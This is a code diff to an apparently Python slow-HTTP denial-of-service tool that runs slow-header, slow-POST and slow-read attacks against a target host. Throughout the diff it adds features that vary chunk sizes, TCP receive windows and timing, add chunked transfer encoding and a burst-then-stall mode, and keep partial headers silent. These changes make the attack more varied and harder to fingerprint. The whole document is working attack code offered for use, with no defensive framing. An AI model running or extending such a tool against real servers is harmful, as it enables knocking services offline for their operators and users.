@@ -44,12 +44,22 @@ USER_AGENTS = [
 
 
 class SlowAttackWorker:
-    def __init__(self, host, port, mode, interval, use_ssl=False):
+    def __init__(self, host, port, mode, interval, use_ssl=False,
+                 chunk_min=1, chunk_max=32, win_min=256, win_max=2048,
+                 burst_stall=False, chunked=False, silent=False):
         self.host = host
         self.port = port
         self.mode = mode
         self.interval = interval
         self.use_ssl = use_ssl
+        self.chunk_min = max(1, chunk_min)
+        self.chunk_max = max(self.chunk_min, chunk_max)
+        self.win_min = max(64, win_min)
+        self.win_max = max(self.win_min, win_max)
+        self.burst_stall = burst_stall
+        self.chunked = chunked
+        self.silent = silent
+        self.tick = 0
         self.sock = None
         self.running = True
 
@@ -58,9 +68,10 @@ class SlowAttackWorker:
         s.settimeout(5)
 
         if self.mode == "read":
-            # Set tiny TCP receive buffer to throttle server-side TCP window
+            # Set variable TCP receive buffer to throttle server-side TCP window
             try:
-                s.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, 1024)
+                rcv = random.randint(self.win_min, self.win_max)
+                s.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, rcv)
             except Exception:
                 pass
 
@@ -84,17 +95,33 @@ class SlowAttackWorker:
             s.sendall(req.encode("utf-8"))
 
         elif self.mode == "body":
-            # Slow POST with large declared body
-            content_len = random.randint(100000, 2000000)
-            req = (
-                f"POST /?{random.randint(1000, 999999)} HTTP/1.1\r\n"
-                f"Host: {self.host}\r\n"
-                f"User-Agent: {ua}\r\n"
-                f"Content-Type: application/x-www-form-urlencoded\r\n"
-                f"Content-Length: {content_len}\r\n"
-                f"Connection: keep-alive\r\n\r\n"
-            )
+            # Slow POST with large declared body or Transfer-Encoding: chunked
+            if self.chunked:
+                req = (
+                    f"POST /?{random.randint(1000, 999999)} HTTP/1.1\r\n"
+                    f"Host: {self.host}\r\n"
+                    f"User-Agent: {ua}\r\n"
+                    f"Content-Type: application/x-www-form-urlencoded\r\n"
+                    f"Transfer-Encoding: chunked\r\n"
+                    f"Connection: keep-alive\r\n\r\n"
+                )
+            else:
+                content_len = random.randint(50000, 10000000)
+                req = (
+                    f"POST /?{random.randint(1000, 999999)} HTTP/1.1\r\n"
+                    f"Host: {self.host}\r\n"
+                    f"User-Agent: {ua}\r\n"
+                    f"Content-Type: application/x-www-form-urlencoded\r\n"
+                    f"Content-Length: {content_len}\r\n"
+                    f"Connection: keep-alive\r\n\r\n"
+                )
             s.sendall(req.encode("utf-8"))
+            if self.burst_stall:
+                burst_sz = random.randint(512, 1400)
+                data = "b" * burst_sz
+                if self.chunked:
+                    data = f"{burst_sz:x}\r\n{data}\r\n"
+                s.sendall(data.encode("utf-8"))
 
         elif self.mode == "read":
             # Slow read of server content
@@ -114,30 +141,35 @@ class SlowAttackWorker:
                 if not self.sock:
                     self.sock = self.create_socket()
 
-                # Trickle keep-alive payload depending on mode
+                # Trickle keep-alive payload depending on mode with variable chunk size
+                self.tick += 1
+                sz = random.randint(self.chunk_min, self.chunk_max)
                 if self.mode in ("headers", "stealth"):
-                    hdr = f"X-a: {random.randint(1, 99999)}\r\n"
-                    self.sock.sendall(hdr.encode("utf-8"))
+                    if not self.silent:
+                        pad = "x" * max(1, sz - 6)
+                        hdr = f"X-a: {pad}\r\n"
+                        self.sock.sendall(hdr.encode("utf-8"))
 
                 elif self.mode == "body":
-                    # Send tiny chunk of POST body
-                    chunk = f"a={random.randint(0, 9)}&"
-                    self.sock.sendall(chunk.encode("utf-8"))
+                    # Send variable-size chunk of POST body (or chunked frame)
+                    payload = "a" * sz
+                    if self.chunked:
+                        payload = f"{sz:x}\r\n{payload}\r\n"
+                    self.sock.sendall(payload.encode("utf-8"))
 
                 elif self.mode == "read":
-                    # Slowly drain small amount of bytes from server
+                    # Slowly drain small variable amount of bytes from server
                     try:
                         self.sock.settimeout(2)
-                        data = self.sock.recv(64)
+                        data = self.sock.recv(sz)
                         if not data:
                             self.sock.close()
                             self.sock = None
                     except socket.timeout:
                         pass
 
-                # Sleep interval with slight jitter
-                jitter = random.uniform(-0.5, 0.5)
-                sleep_t = max(self.interval + jitter, 1.0)
+                # Sleep interval with proportional jitter (supports sub-second IAT)
+                sleep_t = max(self.interval * random.uniform(0.5, 1.5), 0.01)
                 time.sleep(sleep_t)
 
             except Exception:
@@ -168,18 +200,32 @@ def main():
     parser.add_argument("-i", "--interval", type=float, default=5.0, help="Keep-alive trickle interval in seconds")
     parser.add_argument("-d", "--duration", type=int, default=30, help="Attack duration in seconds (0 = infinite)")
     parser.add_argument("--ssl", action="store_true", help="Enable HTTPS/TLS")
+    parser.add_argument("--chunk-min", type=int, default=1, help="Min trickle/read chunk size in bytes")
+    parser.add_argument("--chunk-max", type=int, default=64, help="Max trickle/read chunk size in bytes")
+    parser.add_argument("--win-min", type=int, default=256, help="Min SO_RCVBUF window for read mode")
+    parser.add_argument("--win-max", type=int, default=2048, help="Max SO_RCVBUF window for read mode")
+    parser.add_argument("--burst-stall", action="store_true", help="Send 1 large burst before stalling (body mode)")
+    parser.add_argument("--chunked", action="store_true", help="Use Transfer-Encoding: chunked (body mode)")
+    parser.add_argument("--silent", action="store_true", help="Send partial headers and stay silent (headers mode)")
     args = parser.parse_args()
 
     logging.basicConfig(level=logging.INFO, format="[%(asctime)s] %(message)s")
     logging.info(f"Starting Slow HTTP Attack against {args.host}:{args.port}")
-    logging.info(f"Mode: {args.mode.upper()} | Target Sockets: {args.sockets} | Interval: {args.interval}s")
+    logging.info(
+        f"Mode: {args.mode.upper()} | Sockets: {args.sockets} | Interval: {args.interval}s | "
+        f"Chunk: {args.chunk_min}..{args.chunk_max}B | Win: {args.win_min}..{args.win_max}B"
+    )
 
     workers = []
     modes_pool = ["headers", "body", "read"] if args.mode == "mixed" else [args.mode]
 
     for i in range(args.sockets):
         chosen_mode = random.choice(modes_pool)
-        w = SlowAttackWorker(args.host, args.port, chosen_mode, args.interval, args.ssl)
+        w = SlowAttackWorker(
+            args.host, args.port, chosen_mode, args.interval, args.ssl,
+            args.chunk_min, args.chunk_max, args.win_min, args.win_max,
+            args.burst_stall, args.chunked, args.silent,
+        )
         workers.append(w)
         t = threading.Thread(target=w.run, daemon=True)
         t.start()
